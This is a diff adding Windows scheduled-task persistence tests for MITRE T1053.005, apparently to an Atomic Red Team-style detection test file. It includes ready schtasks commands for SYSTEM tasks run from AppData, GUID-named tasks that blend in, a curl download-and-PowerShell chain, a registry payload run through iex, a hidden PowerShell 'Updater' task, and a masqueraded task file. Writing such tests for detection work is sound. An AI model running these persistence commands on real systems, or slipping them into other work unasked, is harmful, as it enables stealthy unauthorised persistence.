@@ -419,3 +419,146 @@ atomic_tests:
       schtasks /create /TN "ProactiveScan" /TR "wscript.exe \"%APPDATA%\Microsoft\Chkdsk.js\" -scan Kdw6gG7cpOSZsBeH" /SC ONLOGON /F
     cleanup_command: |
       schtasks /Delete /TN "ProactiveScan" /F >nul 2>&1
+- name: Scheduled Task With Command in the Temp Folder
+  description: |
+    Creates a one-time scheduled task whose action runs from the Windows Temp folder. Tasks that launch
+    from Temp are a common persistence/staging indicator.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Temp" /sc once /st 00:00 /tr "C:\Windows\Temp\atomicT1053.exe" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Temp" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task Running as SYSTEM From AppData
+  description: |
+    Creates a scheduled task that runs a binary in the user AppData folder as SYSTEM. Running an AppData
+    payload as SYSTEM is a strong privilege-escalation/persistence indicator.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Sys" /sc daily /st 09:00 /ru SYSTEM /tr "C:\Users\labuser\AppData\Local\atomicT1053.exe" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Sys" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Scheduled Task Named as a GUID
+  description: |
+    Creates a scheduled task whose name is a raw GUID. GUID task names are used to make persistence tasks
+    blend into the many GUID-named system tasks.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "{6B1A1C2D-0000-4000-8000-ATOMIC01053}" /sc once /st 00:00 /tr "calc.exe" /f
+    cleanup_command: |
+      schtasks /delete /tn "{6B1A1C2D-0000-4000-8000-ATOMIC01053}" /f >nul 2>&1
+    name: command_prompt
+- name: One-Time Scheduled Task at Midnight Running a Script Host
+  description: |
+    Creates a one-time task set for 00:00 that launches a script host (wscript). One-off midnight tasks
+    running script interpreters are a known persistence/execution pattern.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Once" /sc once /st 00:00 /tr "wscript.exe C:\Users\Public\atomicT1053.vbs" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Once" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task Launching From ProgramData
+  description: |
+    Creates a scheduled task that runs cmd against a file in C:\ProgramData. Execution of payloads from
+    ProgramData via a task is a persistence indicator.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053PD" /sc daily /st 09:00 /tr "cmd /c C:\ProgramData\atomicT1053.bat" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053PD" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task Downloading via Curl and Running PowerShell
+  description: |
+    Creates a scheduled task whose action chains curl (download) with PowerShell - the download-and-run
+    combo malware schedules for staged delivery. The URL is a local, non-resolving placeholder.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Curl" /sc daily /st 09:00 /tr "cmd /c curl http://127.0.0.1/a -o b.exe && powershell -c exit" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Curl" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task Executing a Registry-Stored Payload
+  description: |
+    Creates a scheduled task whose action reads a value from the registry with Get-ItemProperty and runs
+    it - the fileless "payload stored in registry" execution pattern.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Reg" /sc daily /st 09:00 /tr "powershell -c (Get-ItemProperty HKCU:\Software\AtomicT1053).Payload | iex" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Reg" /f >nul 2>&1
+    name: command_prompt
+- name: PowerSploit/Empire Default Updater Scheduled Task
+  description: |
+    Reproduces the default scheduled task that PowerSploit/Empire create for persistence: a task named
+    Updater that runs non-interactive PowerShell at logon, created from a PowerShell parent.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/ ; https://github.com/PowerShellMafia/PowerSploit
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /Create /TN Updater /TR "powershell.exe -NonI -W Hidden -C exit" /SC ONLOGON /F
+    cleanup_command: |
+      schtasks /delete /tn "Updater" /f >nul 2>&1
+    name: powershell
+- name: Create Scheduled Task From a Masqueraded (Non-.xml) Task File
+  description: |
+    Creates a scheduled task from an XML definition whose file does not use the .xml extension - a
+    masquerading trick so the imported task definition looks like an ordinary text file.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task and file.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      (echo ^<?xml version="1.0"?^>& echo ^<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"^>& echo ^<Triggers/^>^<Actions^>^<Exec^>^<Command^>calc.exe^</Command^>^</Exec^>^</Actions^>^</Task^>)> "%TEMP%\atomicT1053.task"
+      schtasks /create /tn "AtomicT1053Xml" /xml "%TEMP%\atomicT1053.task" /f
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Xml" /f >nul 2>&1
+    name: command_prompt
+- name: Modify an Existing Scheduled Task to Run a Suspicious Command
+  description: |
+    Creates a benign task, then changes its action to run cmd against a file in the Public folder.
+    Re-pointing an existing task (/change) is a stealthier persistence method than creating a new one.
+    Upon successful execution schtasks reports "SUCCESS"; cleanup deletes the task.
+    References: https://attack.mitre.org/techniques/T1053/005/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "AtomicT1053Mod" /sc daily /st 09:00 /tr "notepad.exe" /f
+      schtasks /change /tn "AtomicT1053Mod" /tr "cmd /c C:\Users\Public\atomicT1053.bat"
+    cleanup_command: |
+      schtasks /delete /tn "AtomicT1053Mod" /f >nul 2>&1
+    name: command_prompt
